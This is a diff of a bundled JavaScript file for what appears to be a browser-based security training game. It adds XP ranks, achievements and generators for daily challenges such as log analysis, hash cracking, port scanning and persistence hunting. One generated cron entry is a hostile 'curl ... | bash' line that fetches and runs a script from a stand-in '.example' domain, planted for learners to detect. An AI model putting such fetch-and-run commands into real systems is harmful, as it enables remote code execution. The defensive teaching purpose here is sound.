@@ -1175,12 +1175,12 @@ ${tidy(r.out.replace(/\x1b\[\d+m/g, ""))}</pre>`;
     for (let i = 0; i < parts.length; i++) {
       if (i % 2 === 0) out += esc2(parts[i]);
       else {
-        const code2 = +parts[i];
-        if (code2 === 0) {
+        const code3 = +parts[i];
+        if (code3 === 0) {
           while (open--) out += "</span>";
           open = 0;
-        } else if (AN[code2]) {
-          out += `<span class="an-${AN[code2]}">`;
+        } else if (AN[code3]) {
+          out += `<span class="an-${AN[code3]}">`;
           open++;
         }
       }
@@ -1570,12 +1570,12 @@ ${tidy(r.out.replace(/\x1b\[\d+m/g, ""))}</pre>`;
       this.add(t, { ...C, proto: "TCP", flags: "S", seq });
       this.add(t += gap, { ...S, proto: "TCP", flags: "S.", seq: seq + 5077, ack: seq + 1 });
       this.add(t += gap, { ...C, proto: "TCP", flags: ".", seq: 1 });
-      for (const [mine2, info, data, len] of msgs) {
+      for (const [mine3, info, data, len] of msgs) {
         const n = len ?? data.length;
-        this.add(t += gap, { ...mine2 ? C : S, proto, flags: "P.", info, data, len: n, seq: mine2 ? a : b, ack: mine2 ? b : a });
-        if (mine2) a += n;
+        this.add(t += gap, { ...mine3 ? C : S, proto, flags: "P.", info, data, len: n, seq: mine3 ? a : b, ack: mine3 ? b : a });
+        if (mine3) a += n;
         else b += n;
-        this.add(t += gap / 2, { ...mine2 ? S : C, proto: "TCP", flags: ".", seq: mine2 ? b : a, ack: mine2 ? a : b });
+        this.add(t += gap / 2, { ...mine3 ? S : C, proto: "TCP", flags: ".", seq: mine3 ? b : a, ack: mine3 ? a : b });
       }
       this.add(t += gap, { ...C, proto: "TCP", flags: "F.", seq: a, ack: b });
       this.add(t += gap, { ...S, proto: "TCP", flags: "F.", seq: b, ack: a + 1 });
@@ -1717,8 +1717,8 @@ ${tidy(r.out.replace(/\x1b\[\d+m/g, ""))}</pre>`;
     def2("ip ifconfig", (x) => {
       const a = x.args.filter((q) => !/^-(4|c|color)/.test(q)), br = a.includes("-br") || a.includes("-brief");
       const A = a.filter((q) => q[0] !== "-");
-      const [obj = "addr", act = "show", ...r] = A, h2 = x.h;
-      const is = (full) => full.startsWith(obj);
+      const [obj2 = "addr", act = "show", ...r] = A, h2 = x.h;
+      const is = (full) => full.startsWith(obj2);
       const changed = () => {
         h2.syncNics();
         x.w.emit("hosts");
@@ -1856,7 +1856,7 @@ ${n.addrs.map((q) => `    inet ${c.cyan(q.ip)}/${q.plen} brd ${cidr(`${q.ip}/${q
 `));
         return;
       }
-      throw E2(`Object "${obj}" is unknown, try "ip addr", "ip link", "ip route" or "ip neigh".`);
+      throw E2(`Object "${obj2}" is unknown, try "ip addr", "ip link", "ip route" or "ip neigh".`);
     });
     def2("arp", (x) => {
       x.out(`${pad("Address", 20)} ${pad("HWtype", 7)} ${pad("HWaddress", 19)} Iface
@@ -2214,7 +2214,7 @@ Everything passes. Your flag: ${m2._flag}
   var def = (names, run, o = {}) => names.split(" ").forEach((n) => {
     COMMANDS[n] = { run, ...o };
   });
-  var E = (m2, code2) => new ShErr(m2, code2);
+  var E = (m2, code3) => new ShErr(m2, code3);
   function opt(args, val = "") {
     const V = new Set(val.split(" ")), f2 = {}, _ = [];
     for (let i = 0; i < args.length; i++) {
@@ -3840,9 +3840,9 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
 
   // src/engine/shell.js
   var ShErr = class extends Error {
-    constructor(m2, code2 = 1) {
+    constructor(m2, code3 = 1) {
       super(m2);
-      this.code = code2;
+      this.code = code3;
     }
   };
   function lex(line) {
@@ -4133,9 +4133,9 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
         if (errOut) out(s2);
         else io.out(s2);
       };
-      let code2;
+      let code3;
       try {
-        code2 = await this.call(words, { stdin, out, err, io, tty: last && !outTo });
+        code3 = await this.call(words, { stdin, out, err, io, tty: last && !outTo });
       } finally {
         if (outTo && outTo !== "/dev/null") {
           const p = this.path(outTo);
@@ -4146,7 +4146,7 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
         }
       }
       await chain;
-      return last || streamed ? code2 : this.pipe(cmds, i + 1, strip(buf), io);
+      return last || streamed ? code3 : this.pipe(cmds, i + 1, strip(buf), io);
     }
     need(p, m2, shown) {
       const fs = this.f.h.fs, n = fs.get(p);
@@ -4246,19 +4246,19 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
     }
     async script(text, args, x, u) {
       const save2 = this.f.u;
-      let code2 = 0;
+      let code3 = 0;
       this.frames.push({ ...this.f, u, env: { ...this.f.env, ...Object.fromEntries(args.map((a, i) => [i + 1, a])) } });
       const depth = this.frames.length;
       try {
         for (const l of text.split("\n")) if (l.trim() && !l.startsWith("#")) {
-          code2 = await this.exec(l, { ...x.io, out: x.out, nested: true });
-          if (this.frames.length !== depth) return code2;
+          code3 = await this.exec(l, { ...x.io, out: x.out, nested: true });
+          if (this.frames.length !== depth) return code3;
         }
       } finally {
         if (this.frames.length === depth) this.frames.pop();
       }
       void save2;
-      return code2;
+      return code3;
     }
     async reverse(ip, port, io) {
       const dst = this.w.resolve(ip, this.f.h), l = this.w.listeners.get(`${dst}:${port}`);
@@ -4898,9 +4898,9 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
       node.innerHTML = "";
       const hosts = Object.values(w.hosts);
       const W2 = node.clientWidth || 520, H2 = node.clientHeight || 360;
-      const svg = document.createElementNS("http://www.w3.org/2000/svg", "svg");
-      svg.setAttribute("class", "links");
-      node.append(svg);
+      const svg2 = document.createElementNS("http://www.w3.org/2000/svg", "svg");
+      svg2.setAttribute("class", "links");
+      node.append(svg2);
       const you = hosts.filter((x) => x.kind === "you");
       const servers = hosts.filter((x) => x.kind !== "you");
       const pos = {};
@@ -4918,13 +4918,13 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
       }
       const wire = (y, hh) => {
         const [x1, y1] = pos[y.name], [x2, y2] = pos[hh.name];
-        const ln = document.createElementNS(svg.namespaceURI, "line");
+        const ln = document.createElementNS(svg2.namespaceURI, "line");
         ln.setAttribute("x1", x1);
         ln.setAttribute("y1", y1);
         ln.setAttribute("x2", x2);
         ln.setAttribute("y2", y2);
         ln.setAttribute("class", hh.isolated ? "ln iso" : "ln");
-        svg.append(ln);
+        svg2.append(ln);
       };
       if (w.routed) hosts.forEach((a, i) => hosts.slice(i + 1).forEach((b) => {
         const up = (q) => q.nics.filter((n) => n.up).map((n) => n.seg);
@@ -5824,8 +5824,8 @@ Host: ${u.host}\r
     async run(host, user, line, extra = {}) {
       const sh = new Shell(this, host, user, { quiet: true, ...extra });
       let out = "";
-      const code2 = await sh.exec(line, { out: (s2) => out += s2, prompt: async () => null, signal: extra.signal });
-      return { out, code: code2 };
+      const code3 = await sh.exec(line, { out: (s2) => out += s2, prompt: async () => null, signal: extra.signal });
+      return { out, code: code3 };
     }
   };
   var SHELLS = "/bin/bash";
@@ -5883,8 +5883,8 @@ ${(d.sudoers || []).join("\n")}
       this.syncUsers();
     }
     addUser(n, o = {}) {
-      const uid = o.uid ?? 1e3 + Object.keys(this.users).length - 2;
-      const u = this.users[n] = { name: n, uid, home: o.home || "/home/" + n, shell: o.shell || SHELLS, pass: o.pass ?? null, groups: [n, ...o.groups || []], locked: !!o.locked, gecos: o.gecos || "" };
+      const uid2 = o.uid ?? 1e3 + Object.keys(this.users).length - 2;
+      const u = this.users[n] = { name: n, uid: uid2, home: o.home || "/home/" + n, shell: o.shell || SHELLS, pass: o.pass ?? null, groups: [n, ...o.groups || []], locked: !!o.locked, gecos: o.gecos || "" };
       if (!this.fs.get(u.home)) {
         this.fs.mkdirp(u.home);
         Object.assign(this.fs.get(u.home), { owner: n, group: n, mode: n === "root" ? 448 : 488 });
@@ -9729,9 +9729,859 @@ TODO: stop leaving passwords.old world-readable in /srv/share
     }
   };
 
+  // src/progress/xp.js
+  var SAVE_KEY = "bp-progress";
+  var RANKS = [
+    { name: "Initiate", at: 0 },
+    { name: "Scout", at: 100 },
+    { name: "Operative", at: 400 },
+    { name: "Breaker", at: 900 },
+    { name: "Infiltrator", at: 1600 },
+    { name: "Sentinel", at: 2600 },
+    { name: "Vanguard", at: 4e3 },
+    { name: "Warden", at: 6e3 },
+    { name: "Shadow Knight", at: 8500 },
+    { name: "Arch Knight", at: 12e3 }
+  ].map((r, i) => ({ ...r, tier: i }));
+  function rankFor(xp) {
+    let r = RANKS[0];
+    for (const x of RANKS) if (xp >= x.at) r = x;
+    const next = RANKS[r.tier + 1] || null;
+    return { ...r, next, into: xp - r.at, span: next ? next.at - r.at : 0, pct: next ? (xp - r.at) / (next.at - r.at) : 1 };
+  }
+  var XP = {
+    mission: (m2, level) => (50 + 50 * (m2?.level || 1)) * (level === "expert" ? 1.5 : 1),
+    chapter: (level) => level === "expert" ? 300 : 200,
+    campaign: 500,
+    flag: 30,
+    liveFirst: 200,
+    liveDaily: 40,
+    daily: (streak) => 75 + 10 * Math.min(Math.max(streak - 1, 0), 7)
+  };
+  var p22 = (n) => String(n).padStart(2, "0");
+  var dayKey = (d = /* @__PURE__ */ new Date()) => `${d.getFullYear()}-${p22(d.getMonth() + 1)}-${p22(d.getDate())}`;
+  var dayNum = (key) => {
+    const [y, m2, d] = key.split("-").map(Number);
+    return Math.round(Date.UTC(y, m2 - 1, d) / 864e5);
+  };
+  var keyOfNum = (n) => new Date(n * 864e5).toISOString().slice(0, 10);
+  function streakOf(days, today) {
+    let n = dayNum(today);
+    if (!days[keyOfNum(n)]) n--;
+    let s2 = 0;
+    while (days[keyOfNum(n)]) {
+      s2++;
+      n--;
+    }
+    return s2;
+  }
+  function bestStreak(days) {
+    let best = 0, run = 0, prev = null;
+    for (const n of Object.keys(days).map(dayNum).sort((a, b) => a - b)) {
+      run = prev !== null && n === prev + 1 ? run + 1 : 1;
+      prev = n;
+      best = Math.max(best, run);
+    }
+    return best;
+  }
+  var count = (id, icon2, name, desc, xp, get2, need) => ({ id, icon: icon2, name, desc, xp, progress: (c2) => [Math.min(get2(c2), need), need] });
+  function achievementsFor(missions, tracks) {
+    const deep = missions.filter((m2) => m2.level >= 4).map((m2) => m2.id);
+    return [
+      count("first-blood", "target", "First blood", "Complete your first mission.", 25, (c2) => c2.done.size, 1),
+      count("missions-5", "book", "Field tested", "Complete 5 missions.", 50, (c2) => c2.done.size, 5),
+      count("missions-15", "book", "Hardened", "Complete 15 missions.", 100, (c2) => c2.done.size, 15),
+      count("missions-30", "book", "Veteran", "Complete 30 missions.", 200, (c2) => c2.done.size, 30),
+      count("deep-end", "swords", "Deep end", "Complete a mission of level 4 or higher.", 50, (c2) => deep.filter((i) => c2.done.has(i)).length, 1),
+      ...tracks.map((t) => {
+        const ids = missions.filter((m2) => m2.track === t).map((m2) => m2.id);
+        return ids.length ? count("track-" + t.toLowerCase().replace(/\W+/g, "-"), "shield", `${t} cleared`, `Complete every ${t} mission.`, 100, (c2) => ids.filter((i) => c2.done.has(i)).length, ids.length) : null;
+      }).filter(Boolean),
+      count("flag-1", "flag", "Trespasser", "Capture a flag in TAyriBox free-play.", 25, (c2) => c2.stat("flags"), 1),
+      count("flag-all", "flag", "Clean sweep", "Capture every TAyriBox flag in one run.", 150, (c2) => c2.stat("sweeps"), 1),
+      count("live-win", "shield", "Held the line", "Win a live defense.", 50, (c2) => c2.stat("liveWins"), 1),
+      count("live-early", "shield", "Never got in", "Win a live defense before the attacker logs in.", 100, (c2) => c2.stat("liveClean"), 1),
+      count("live-5", "swords", "Standing watch", "Win 5 live defenses.", 100, (c2) => c2.stat("liveWins"), 5),
+      count("daily-1", "day", "Reporting in", "Solve a daily challenge.", 25, (c2) => Object.keys(c2.days).length, 1),
+      count("daily-clean", "day", "One shot", "Solve a daily challenge on the first answer.", 25, (c2) => Object.values(c2.days).filter((d) => d.tries === 1).length, 1),
+      count("daily-fast", "day", "Under pressure", "Solve a daily challenge in under 2 minutes.", 50, (c2) => Object.values(c2.days).filter((d) => d.secs < 120).length, 1),
+      count("streak-3", "flame", "Three in a row", "Reach a 3 day streak.", 50, (c2) => bestStreak(c2.days), 3),
+      count("streak-7", "flame", "Full week", "Reach a 7 day streak.", 100, (c2) => bestStreak(c2.days), 7),
+      count("streak-30", "flame", "Sworn in", "Reach a 30 day streak.", 300, (c2) => bestStreak(c2.days), 30),
+      count("daily-25", "day", "Regular", "Solve 25 daily challenges.", 150, (c2) => Object.keys(c2.days).length, 25)
+    ];
+  }
+  var obj = (x) => x && typeof x === "object" && !Array.isArray(x) ? x : {};
+  var num = (x) => Number.isFinite(x) && x > 0 ? x : 0;
+  var Progression = class {
+    /* done: the live Set of completed mission ids, owned by the app */
+    constructor({ storage, missions, tracks, done, now = () => /* @__PURE__ */ new Date() }) {
+      Object.assign(this, { storage, missions, done, now });
+      this.subs = /* @__PURE__ */ new Set();
+      this.achievements = achievementsFor(missions, tracks);
+      let raw = {};
+      try {
+        raw = obj(JSON.parse(storage.getItem(SAVE_KEY) || "{}"));
+      } catch {
+      }
+      this.isNew = !raw.v;
+      const awards = {};
+      for (const [k, v] of Object.entries(obj(raw.awards))) if (num(v)) awards[k] = v;
+      const days = {};
+      for (const [k, v] of Object.entries(obj(raw.days))) if (/^\d{4}-\d\d-\d\d$/.test(k)) days[k] = { secs: num(v?.secs), tries: num(v?.tries) || 1 };
+      this.s = { ...raw, v: 1, awards, days, stats: obj(raw.stats), got: obj(raw.got) };
+      const before = this.xp;
+      for (const id of done) this.s.awards["mission:" + id] ??= XP.mission(missions.find((m2) => m2.id === id));
+      this.check(true);
+      this.recovered = this.xp - before;
+      this.save();
+    }
+    on(fn) {
+      this.subs.add(fn);
+      return () => this.subs.delete(fn);
+    }
+    emit(e) {
+      for (const f2 of [...this.subs]) f2(e);
+    }
+    save() {
+      try {
+        this.storage.setItem(SAVE_KEY, JSON.stringify(this.s));
+      } catch {
+      }
+    }
+    get xp() {
+      return Object.values(this.s.awards).reduce((a, b) => a + b, 0);
+    }
+    get rank() {
+      return rankFor(this.xp);
+    }
+    get days() {
+      return this.s.days;
+    }
+    get today() {
+      return dayKey(this.now());
+    }
+    get streak() {
+      return streakOf(this.s.days, this.today);
+    }
+    /* the streak as it would stand once `day` is solved */
+    streakIf(day) {
+      return streakOf({ ...this.s.days, [day]: {} }, day);
+    }
+    get best() {
+      return bestStreak(this.s.days);
+    }
+    stat(k) {
+      return num(this.s.stats[k]);
+    }
+    bump(k) {
+      this.s.stats[k] = this.stat(k) + 1;
+    }
+    has(id) {
+      return !!this.s.got[id];
+    }
+    /* returns the XP actually gained (0 when this key was already worth as much) */
+    award(key, xp, label = "") {
+      const had = num(this.s.awards[key]), gained = Math.max(0, Math.round(num(xp)) - had);
+      const old = this.rank.tier;
+      if (gained) {
+        this.s.awards[key] = had + gained;
+        this.emit({ type: "xp", gained, label, key });
+      }
+      this.check();
+      this.save();
+      if (this.rank.tier > old) this.emit({ type: "rank", rank: this.rank });
+      return gained;
+    }
+    check(quiet = false) {
+      for (const a of this.achievements) {
+        if (this.has(a.id)) continue;
+        const [n, of] = a.progress(this);
+        if (n < of) continue;
+        this.s.got[a.id] = this.now().getTime();
+        this.s.awards["ach:" + a.id] = a.xp;
+        if (!quiet) this.emit({ type: "achievement", a });
+      }
+    }
+    /* ---- things the app reports ---- */
+    mission(m2, level) {
+      return this.award("mission:" + m2.id, XP.mission(m2, level), m2.title);
+    }
+    chapter(id, level) {
+      return this.award("chapter:" + id, XP.chapter(level), "Campaign chapter");
+    }
+    campaign() {
+      return this.award("campaign", XP.campaign, "Campaign complete");
+    }
+    flag(name) {
+      this.bump("flags");
+      return this.award("flag:" + name, XP.flag, name);
+    }
+    sweep() {
+      this.bump("sweeps");
+      return this.award("sweep", 0);
+    }
+    live({ win, clean: clean2 }) {
+      if (!win) return 0;
+      this.bump("liveWins");
+      if (clean2) this.bump("liveClean");
+      return this.s.awards["live:first"] ? this.award("live:" + this.today, XP.liveDaily, "Live defense") : this.award("live:first", XP.liveFirst, "Live defense");
+    }
+    /* day is the date the puzzle belongs to, even if it is solved after midnight */
+    daily(day, { secs, tries }) {
+      if (this.s.days[day]) return 0;
+      this.s.days[day] = { secs: Math.round(secs), tries };
+      return this.award("daily:" + day, XP.daily(streakOf(this.s.days, day)), "Daily challenge");
+    }
+  };
+
+  // src/progress/rng.js
+  function seedOf(s2) {
+    let h2 = 2166136261;
+    for (const ch of String(s2)) {
+      h2 ^= ch.charCodeAt(0);
+      h2 = Math.imul(h2, 16777619);
+    }
+    return h2 >>> 0;
+  }
+  var Rng = class {
+    constructor(seed) {
+      this.a = seedOf(seed);
+    }
+    next() {
+      let t = this.a = this.a + 1831565813 | 0;
+      t = Math.imul(t ^ t >>> 15, 1 | t);
+      t = t + Math.imul(t ^ t >>> 7, 61 | t) ^ t;
+      return ((t ^ t >>> 14) >>> 0) / 4294967296;
+    }
+    int(a, b) {
+      return a + Math.floor(this.next() * (b - a + 1));
+    }
+    pick(a) {
+      return a[this.int(0, a.length - 1)];
+    }
+    shuffle(a) {
+      const o = [...a];
+      for (let i = o.length - 1; i > 0; i--) {
+        const j = this.int(0, i);
+        [o[i], o[j]] = [o[j], o[i]];
+      }
+      return o;
+    }
+    some(a, n) {
+      return this.shuffle(a).slice(0, n);
+    }
+  };
+
+  // src/progress/daily.js
+  var PEOPLE2 = "nora sam mira deploy alice victor lena omar ruth ivan tess hugo dana felix priya jonas marta kenji elin pavel".split(" ");
+  var HOSTS = "web mail files db build git vpn wiki print cache queue proxy metrics backup".split(" ");
+  var CODE = "granite ember hollow raven iron cinder marrow talon obsidian frost anvil thorn slate vesper gallow basalt".split(" ");
+  var p23 = (n) => String(n).padStart(2, "0");
+  var outside = (r) => `${r.pick(["203.0.113", "198.51.100", "192.0.2"])}.${r.int(20, 240)}`;
+  var uniq = (n, make) => {
+    const s2 = /* @__PURE__ */ new Set();
+    while (s2.size < n) s2.add(make());
+    return [...s2];
+  };
+  var clock = (s2) => `${p23(Math.floor(s2 / 3600) % 24)}:${p23(Math.floor(s2 / 60) % 60)}:${p23(s2 % 60)}`;
+  var code2 = (r) => `${r.pick(CODE)}-${r.pick(CODE)}-${r.int(100, 999)}`;
+  var mine2 = (c2) => ({ c: c2, owner: "learner" });
+  var onDesk = (files) => (w) => {
+    attacker(w, { files: Object.fromEntries(Object.entries(files).map(([k, v]) => ["/home/learner/" + k, mine2(v)])) });
+    return { host: "tayri", user: "learner" };
+  };
+  var onSoc = (setup) => (w) => {
+    const h2 = soc(w);
+    setup(h2, w);
+    return { host: "soc", user: "analyst" };
+  };
+  var MON2 = "Jan Feb Mar Apr May Jun Jul Aug Sep Oct Nov Dec".split(" ");
+  var KINDS = {
+    refused(r, day) {
+      const [, m2, d] = day.split("-"), date = `${d}/${MON2[m2 - 1]}/${day.slice(0, 4)}`;
+      const [bad, loud, ...rest] = uniq(7, () => outside(r));
+      const V = r.pick([{ st: 403, path: ["/admin", "/admin/users", "/backup", "/private"], what: "was turned away with a **403**" }, { st: 401, path: ["/login", "/api/token", "/api/session"], what: "failed to sign in, a **401**," }, { st: 404, path: ["/old", "/.git", "/test.php", "/wp-login.php", "/config.bak"], what: "asked for pages that do not exist, a **404**," }]);
+      const L = [];
+      const hit = (ip, st, path) => L.push([ip, st, path]);
+      const n = r.int(17, 26);
+      for (let i = 0; i < n; i++) hit(bad, V.st, r.pick(V.path));
+      for (let i = 0; i < n + r.int(15, 25); i++) hit(loud, 200, r.pick(["/", "/products", "/reviews", "/search?q=rope"]));
+      for (const ip of [loud, ...rest]) {
+        for (let i = r.int(2, 9); i > 0; i--) hit(ip, V.st, r.pick(V.path));
+        for (let i = r.int(3, 9); i > 0; i--) hit(ip, 200, r.pick(["/", "/products", "/reviews"]));
+      }
+      let t = r.int(2e4, 6e4);
+      const log = r.shuffle(L).map(([ip, st, path]) => `${ip} - - [${date}:${clock(t += r.int(1, 40))} +0000] "GET ${path} HTTP/1.1" ${st} ${r.int(120, 990)}`).join("\n") + "\n";
+      return {
+        title: "The one who kept knocking",
+        skill: "Log reading",
+        tools: ["grep", "awk", "sort", "uniq"],
+        answer: bad,
+        form: "an IP address",
+        brief: `\`access.log\` in your home folder holds a slice of today's web traffic. Most of it is honest. One visitor ${V.what} far more often than anyone else.
+
+The busiest visitor overall is not the one you want.`,
+        ask: `Which IP address got the most ${V.st} answers?`,
+        build: onDesk({ "access.log": log })
+      };
+    },
+    cracked(r) {
+      const [algo, fn] = r.pick([["MD5", md52], ["SHA-1", sha12], ["SHA-256", sha2562]]), who = r.some(PEOPLE2, 5), weak2 = r.pick(who), pw = r.pick(WORDS.slice(30));
+      const dump = who.map((u) => `${u}:${fn(u === weak2 ? pw : code2(r) + code2(r))}`).join("\n") + "\n";
+      return {
+        title: "Five hashes, one mistake",
+        skill: "Passwords",
+        tools: ["hashid", "john", "hashcat"],
+        answer: pw,
+        form: "a password",
+        brief: `A database leaked and \`dump.txt\` holds five password hashes. Four people chose well. One picked something from the common password list at \`/usr/share/wordlists/common.txt\`.`,
+        ask: "What is the weak password?",
+        build: onDesk({ "dump.txt": dump })
+      };
+    },
+    layers(r) {
+      const hex = (s3) => [...s3].map((c2) => c2.charCodeAt(0).toString(16).padStart(2, "0")).join(""), rot = (s3) => s3.replace(/[a-z]/gi, (c2) => {
+        const b = c2 <= "Z" ? 65 : 97;
+        return String.fromCharCode((c2.charCodeAt(0) - b + 13) % 26 + b);
+      });
+      const F = { rot, hex, b64: b64e }, order = r.pick([["rot", "b64"], ["rot", "hex"], ["b64", "hex"], ["hex", "b64"], ["rot", "b64", "hex"], ["rot", "hex", "b64"], ["b64", "b64", "hex"]]);
+      const key = code2(r);
+      let s2 = `meet at the ${r.pick(["north", "south", "east", "west"])} gate, the passphrase is ${key}`;
+      for (const k of order) s2 = F[k](s2);
+      return {
+        title: "Wrapped twice, or more",
+        skill: "Encoding",
+        tools: ["base64", "xxd", "tr"],
+        answer: key,
+        form: "word-word-number",
+        brief: `A message was caught on its way out of the network and saved as \`intercept.txt\`. It is not encrypted, only wrapped in ${order.length} layers of encoding. Base64, hex and ROT13 are the usual suspects.
+
+Peel them off one at a time.`,
+        ask: "What is the passphrase?",
+        build: onDesk({ "intercept.txt": s2 + "\n" })
+      };
+    },
+    oddport(r) {
+      const names = r.some(HOSTS, 4).map((n) => n + "01"), ports = uniq(4, () => r.int(10001, 64e3)), rogue = r.int(0, 3), svc = r.pick(["telemetry", "sync", "agent", "updater"]);
+      const ok2 = names.map((n, i) => i === rogue ? null : `${n}  ${ports[i]}/tcp  ${svc}`).filter(Boolean).join("\n");
+      return {
+        title: "A door nobody ordered",
+        skill: "Scanning",
+        tools: ["nmap"],
+        answer: String(ports[rogue]),
+        form: "a port number",
+        brief: `Four servers live in \`10.10.10.0/24\`. The list of approved high ports is in \`approved.txt\`. One server is listening above port 10000 without being on that list, and a default scan will not look that high.`,
+        ask: "Which port is open without approval?",
+        build: (w) => {
+          const e = onDesk({ "approved.txt": `Approved services above port 10000
+${ok2}
+` })(w);
+          names.forEach((n, i) => w.addHost({ name: n, ips: [`10.10.10.${20 + i * 10}`], role: "Server", services: [{ name: "ssh" }, { name: svc, product: svc, version: "2.1", port: ports[i] }] }));
+          return e;
+        }
+      };
+    },
+    stolen(r, day) {
+      const bad = outside(r), who = r.some(PEOPLE2, 7), victim = r.pick(who.slice(0, 5)), [, m2, d] = day.split("-");
+      const L = [];
+      const say = (u, ip, ok2) => L.push(`sshd[${r.int(2e3, 9e3)}]: ${ok2 ? "Accepted" : "Failed"} password for ${u} from ${ip} port ${r.int(3e4, 6e4)} ssh2`);
+      const from = Object.fromEntries(who.map((u) => [u, `10.10.20.${r.int(20, 200)}`]));
+      for (let i = 0; i < 46; i++) {
+        say(r.pick(who.slice(0, 5)), bad, false);
+        if (r.next() < 0.35) {
+          const u = r.pick(who);
+          if (r.next() < 0.3) say(u, from[u], false);
+          say(u, from[u], true);
+        }
+        if (i === 37) say(victim, bad, true);
+      }
+      let t = r.int(3e3, 6e4);
+      const log = L.map((l) => `${MON2[m2 - 1]} ${String(+d).padStart(2)} ${clock(t += r.int(1, 25))} web01 ${l}`).join("\n") + "\n";
+      return {
+        title: "Which account fell?",
+        skill: "Log reading",
+        tools: ["grep", "awk"],
+        answer: victim,
+        form: "a user name",
+        brief: `Someone outside the company spent the night guessing passwords for several accounts. \`auth.log\` has every attempt. Staff always log in from \`10.10.20.x\`.
+
+Most guesses failed. One did not.`,
+        ask: "Whose account did the attacker get into?",
+        build: onDesk({ "auth.log": log })
+      };
+    },
+    impostor(r) {
+      const pid = r.int(2e3, 8900), ip = outside(r), fake = r.pick(["kworker/2:1", "systemd-udevd", "dbus-daemon", "cron -f", "rsyslogd -n"]), dir = r.pick(["/dev/shm/", "/tmp/.X11/", "/var/tmp/.cache/"]);
+      return {
+        title: "Hiding in plain sight",
+        skill: "Processes",
+        tools: ["ps", "ss"],
+        answer: String(pid),
+        form: "a process number",
+        brief: `This console is behaving oddly. Something is running that borrowed the name of a normal system process, but it was started from a folder where no system program lives, and it is talking to an address outside the network.`,
+        ask: "What is the PID of the impostor?",
+        build: onSoc((h2) => {
+          const used = /* @__PURE__ */ new Set([pid]);
+          const np = () => {
+            let n;
+            do
+              n = r.int(1300, 8900);
+            while (used.has(n));
+            used.add(n);
+            return n;
+          };
+          for (const [u, c2] of r.shuffle([["root", "/usr/lib/systemd/systemd-udevd"], ["root", "/usr/bin/dbus-daemon --system"], ["root", "/usr/sbin/rsyslogd -n"], ["root", "[kworker/2:1]"], ["analyst", "/usr/bin/python3 /opt/reports/daily.py"], ["analyst", "-bash"], ["www-data", "nginx: worker process"]])) h2.proc(u, c2, { pid: np() });
+          const good = np();
+          h2.proc("analyst", "/usr/bin/ssh ops@web01", { pid: good });
+          h2.conns.push({ pid: good, local: `10.10.20.5:${r.int(4e4, 6e4)}`, peer: "10.10.20.20:22", prog: "ssh" });
+          h2.proc(r.pick(["root", "www-data", "analyst"]), dir + fake, { pid, cpu: r.int(3, 40) });
+          h2.conns.push({ pid, local: `10.10.20.5:${r.int(4e4, 6e4)}`, peer: `${ip}:${r.pick([443, 4444, 8443, 53])}`, prog: fake.split(/[ /]/)[0] });
+        })
+      };
+    },
+    suid(r) {
+      const name = r.pick(["logrotate-helper", "sysbackup", "netcheck", "printd", "diskstat", "updatectl", "mailq2"]), dir = r.pick(["/opt/tools", "/usr/local/bin", "/usr/local/lib", "/srv/scripts", "/var/www", "/usr/share/misc"]), path = `${dir}/${name}`;
+      return {
+        title: "Borrowed crown",
+        skill: "Permissions",
+        tools: ["find", "ls"],
+        answer: path,
+        accept: [name],
+        form: "a file path",
+        brief: `A **SUID** program runs with the rights of its owner, whoever starts it. A few system tools need that: \`sudo\`, \`su\` and \`passwd\`. An attacker left one more behind, owned by root, as a way back in.`,
+        ask: "Where is the planted SUID file?",
+        build: onSoc((h2) => {
+          h2.fs.put(path, `\x7FELF ${name}`, { mode: 2541 });
+          for (const n of r.some(["cleanup", "rotate", "sync-time", "healthcheck"], 3)) h2.fs.put(`${dir}/${n}`, `\x7FELF ${n}`, { mode: 493 });
+        })
+      };
+    },
+    cronjob(r) {
+      const dom = `${r.pick(["cdn", "static", "img", "update"])}-${r.pick(CODE)}.${r.pick(["example", "test"])}`, files = r.some(["logrotate", "backup", "certs", "metrics", "cleanup", "timesync", "reports"], 6), bad = r.int(0, 5);
+      const good = ["/usr/local/bin/run-task --quiet", "curl -s http://metrics.tayri.lab/ping", "find /var/log -mtime +30 -delete", "curl -s http://files.tayri.lab/list.txt -o /tmp/list.txt", "systemctl reload nginx"];
+      return {
+        title: "Every five minutes",
+        skill: "Persistence",
+        tools: ["ls", "cat", "grep"],
+        answer: dom,
+        form: "a domain name",
+        brief: `A cleaned server keeps getting infected again. Something on it downloads the malware on a schedule. System jobs are kept in \`/etc/cron.d\`, and every address the company owns ends in \`tayri.lab\`.`,
+        ask: "Which outside domain does the bad job download from?",
+        build: onSoc((h2) => files.forEach((f2, i) => h2.fs.put("/etc/cron.d/" + f2, `# ${f2}
+${i === bad ? `*/5 * * * * root curl -s http://${dom}/${r.pick(["x", "i", "run", "init"])}.sh | bash` : `${r.int(0, 59)} ${r.int(0, 23)} * * * root ${r.pick(good)}`}
+`)))
+      };
+    },
+    hiddenpath(r) {
+      const dirs = r.some(DIRS.filter((d) => /^[a-z]{3,}$/.test(d) && !["login", "logout"].includes(d)), 4), flag = `FLAG{${code2(r)}}`, team = r.pick(["Harbor Freight Ops", "Northline Couriers", "Stillwater Dental", "Kestrel Archive"]);
+      return {
+        title: "Not on the menu",
+        skill: "Web recon",
+        tools: ["gobuster", "curl"],
+        answer: flag,
+        accept: [flag.slice(5, -1)],
+        form: "FLAG{...}",
+        brief: `The site at \`http://site.tayri.lab\` links to nothing but its home page. The developers left other folders on it and hoped nobody would guess the names. A list of common ones is in \`/usr/share/wordlists/dirs.txt\`.`,
+        ask: "What flag is hidden in one of the unlinked folders?",
+        build: (w) => {
+          const e = onDesk({})(w);
+          const R = { "/": `<h1>${team}</h1><p>We will be back soon.</p>` };
+          dirs.forEach((d, i) => R["/" + d] = i ? `<h1>${d}</h1><p>${r.pick(["Nothing here yet.", "Moved to the new server.", "Coming soon."])}</p>` : `<h1>${d}</h1><!-- remove before launch: ${flag} -->`);
+          w.addHost({ name: "site01", ips: ["10.10.10.20"], dns: ["site.tayri.lab"], role: "Web site", services: [{ name: "nginx", site: new PageSite(R) }] });
+          return e;
+        }
+      };
+    },
+    firewall(r) {
+      const all = r.some([22, 25, 53, 80, 443, 993, 3306, 5432, 6379, 8080, 8443, 9090, 9200, 27017], 7), bad = all[0], ok2 = all.slice(1, 6), shut = all[6];
+      return {
+        title: "One rule too many",
+        skill: "Firewall",
